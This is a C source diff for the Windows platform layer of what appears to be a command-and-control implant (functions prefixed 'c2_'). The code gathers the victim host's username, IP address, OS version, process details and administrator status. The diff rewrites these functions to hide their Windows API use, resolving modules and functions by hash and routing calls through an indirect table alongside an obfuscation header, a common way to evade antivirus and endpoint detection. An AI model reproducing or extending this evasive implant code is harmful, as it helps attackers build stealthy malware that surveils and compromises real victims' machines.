@@ -9,7 +9,11 @@
 
 #include "platform.h"
 
+#include "api.h"
+#include "api_hash.h"
+#include "ndll.h"
 #include "obf.h"
+
 // clang-format off
 #include <winsock2.h>
 #include <windows.h>
@@ -52,7 +56,7 @@ int c2_platform_username(char *out, size_t cap) {
     return -1;
   char user[128];
   DWORD n = (DWORD)sizeof(user);
-  if (!GetUserNameA(user, &n)) {
+  if (!c2_wa.get_user_name_a(user, &n)) {
     out[0] = '\0';
     return -1;
   }
@@ -91,11 +95,11 @@ void c2_platform_process_facts(c2_process_facts *out) {
   if (cmdline != NULL)
     snprintf(out->cmdline, sizeof(out->cmdline), "%s", cmdline);
 
-  HMODULE ntdll = GetModuleHandleA("ntdll.dll");
-  c2_nt_query_info_fn query = ntdll != NULL
-                                  ? (c2_nt_query_info_fn)(void *)GetProcAddress(
-                                        ntdll, "NtQueryInformationProcess")
-                                  : NULL;
+  void *ntdll = c2_win_module_find_hash(C2_HASH_MOD_NTDLL);
+  c2_nt_query_info_fn query =
+      ntdll != NULL ? (c2_nt_query_info_fn)c2_win_module_symbol_hash(
+                          ntdll, C2_HASH_NTQUERYINFORMATIONPROCESS, 0)
+                    : NULL;
   if (query != NULL) {
     c2_process_basic_information pbi;
     ULONG returned = 0;
@@ -108,13 +112,34 @@ void c2_platform_process_facts(c2_process_facts *out) {
   }
 }
 
+static int adapter_ipv4(IP_ADAPTER_ADDRESSES *addrs, char *out, size_t cap) {
+  for (IP_ADAPTER_ADDRESSES *aa = addrs; aa != NULL; aa = aa->Next) {
+    if (aa->IfType == IF_TYPE_SOFTWARE_LOOPBACK ||
+        aa->OperStatus != IfOperStatusUp)
+      continue;
+    for (IP_ADAPTER_UNICAST_ADDRESS *ua = aa->FirstUnicastAddress; ua != NULL;
+         ua = ua->Next) {
+      if (ua->Address.lpSockaddr == NULL ||
+          ua->Address.lpSockaddr->sa_family != AF_INET)
+        continue;
+      const struct sockaddr_in *sin =
+          (const struct sockaddr_in *)ua->Address.lpSockaddr;
+      if (sin->sin_addr.s_addr == htonl(INADDR_LOOPBACK))
+        continue;
+      if (inet_ntop(AF_INET, &sin->sin_addr, out, (size_t)cap) != NULL)
+        return 0;
+    }
+  }
+  return -1;
+}
+
 int c2_platform_primary_ip(char *out, size_t cap) {
   if (out == NULL || cap == 0)
     return -1;
   ULONG size = 0;
   DWORD flags = GAA_FLAG_SKIP_ANYCAST | GAA_FLAG_SKIP_MULTICAST |
                 GAA_FLAG_SKIP_DNS_SERVER;
-  if (GetAdaptersAddresses(AF_INET, flags, NULL, NULL, &size) !=
+  if (c2_wa.get_adapters_addresses(AF_INET, flags, NULL, NULL, &size) !=
           ERROR_BUFFER_OVERFLOW ||
       size == 0)
     return -1;
@@ -123,28 +148,9 @@ int c2_platform_primary_ip(char *out, size_t cap) {
   if (addrs == NULL)
     return -1;
   int rc = -1;
-  if (GetAdaptersAddresses(AF_INET, flags, NULL, addrs, &size) == NO_ERROR) {
-    for (IP_ADAPTER_ADDRESSES *aa = addrs; aa != NULL; aa = aa->Next) {
-      if (aa->IfType == IF_TYPE_SOFTWARE_LOOPBACK ||
-          aa->OperStatus != IfOperStatusUp)
-        continue;
-      for (IP_ADAPTER_UNICAST_ADDRESS *ua = aa->FirstUnicastAddress; ua != NULL;
-           ua = ua->Next) {
-        if (ua->Address.lpSockaddr == NULL ||
-            ua->Address.lpSockaddr->sa_family != AF_INET)
-          continue;
-        const struct sockaddr_in *sin =
-            (const struct sockaddr_in *)ua->Address.lpSockaddr;
-        if (sin->sin_addr.s_addr == htonl(INADDR_LOOPBACK))
-          continue;
-        if (inet_ntop(AF_INET, &sin->sin_addr, out, (socklen_t)cap) != NULL) {
-          rc = 0;
-          goto done;
-        }
-      }
-    }
-  }
-done:
+  if (c2_wa.get_adapters_addresses(AF_INET, flags, NULL, addrs, &size) ==
+      NO_ERROR)
+    rc = adapter_ipv4(addrs, out, cap);
   free(addrs);
   return rc;
 }
@@ -160,10 +166,10 @@ typedef LONG(WINAPI *c2_rtl_get_version_fn)(OSVERSIONINFOW *);
 int c2_platform_os_version(char *out, size_t cap) {
   if (out == NULL || cap == 0)
     return -1;
-  HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+  void *ntdll = c2_win_module_find_hash(C2_HASH_MOD_NTDLL);
   c2_rtl_get_version_fn getver =
-      ntdll != NULL ? (c2_rtl_get_version_fn)(void *)GetProcAddress(
-                          ntdll, "RtlGetVersion")
+      ntdll != NULL ? (c2_rtl_get_version_fn)c2_win_module_symbol_hash(
+                          ntdll, C2_HASH_RTLGETVERSION, 0)
                     : NULL;
   if (getver != NULL) {
     OSVERSIONINFOW vi;
@@ -181,12 +187,12 @@ int c2_platform_os_version(char *out, size_t cap) {
 
 int c2_platform_is_elevated(void) {
   HANDLE token = NULL;
-  if (!OpenProcessToken(GetCurrentProcess(), TOKEN_QUERY, &token))
+  if (!c2_wa.open_process_token(GetCurrentProcess(), TOKEN_QUERY, &token))
     return 0;
   TOKEN_ELEVATION elevation;
   DWORD returned = 0;
-  BOOL ok = GetTokenInformation(token, TokenElevation, &elevation,
-                                (DWORD)sizeof(elevation), &returned);
+  BOOL ok = c2_wa.get_token_information(token, TokenElevation, &elevation,
+                                        (DWORD)sizeof(elevation), &returned);
   CloseHandle(token);
   return ok && elevation.TokenIsElevated != 0;
 }
@@ -206,8 +212,8 @@ int c2_platform_random(uint8_t *buf, size_t len) {
     return 0;
   if (len > 0xffffffffu)
     return -1;
-  NTSTATUS status =
-      BCryptGenRandom(NULL, buf, (ULONG)len, BCRYPT_USE_SYSTEM_PREFERRED_RNG);
+  NTSTATUS status = c2_wa.bcrypt_gen_random(NULL, buf, (ULONG)len,
+                                            BCRYPT_USE_SYSTEM_PREFERRED_RNG);
   return status == 0 ? 0 : -1;
 }
 
